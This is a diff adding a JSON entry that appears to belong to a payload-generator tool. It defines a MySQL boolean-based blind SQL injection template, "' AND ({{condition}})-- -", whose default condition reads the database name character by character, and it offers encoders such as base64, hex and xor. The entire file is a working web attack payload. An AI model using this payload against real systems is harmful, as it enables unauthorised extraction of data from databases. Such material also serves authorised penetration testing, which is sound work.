@@ -1,0 +1,31 @@
+{
+  "id": "sqli.mysql.blind",
+  "category": "sqli",
+  "name": "MySQL boolean-based blind injection",
+  "description": "True/false condition; observe page/response difference. MySQL.",
+  "fields": [
+    {
+      "name": "condition",
+      "type": "string",
+      "label": "Boolean condition",
+      "default": "SUBSTRING((SELECT database()),1,1)='a'",
+      "description": "True/false condition to test"
+    }
+  ],
+  "template": "' AND ({{condition}})-- -",
+  "outputFormats": [
+    "raw",
+    "url",
+    "base64"
+  ],
+  "encoders": [
+    "none",
+    "base64",
+    "hex",
+    "url",
+    "xor"
+  ],
+  "escapeContext": "none",
+  "lineEnding": "LF",
+  "trailingNewline": false
+}
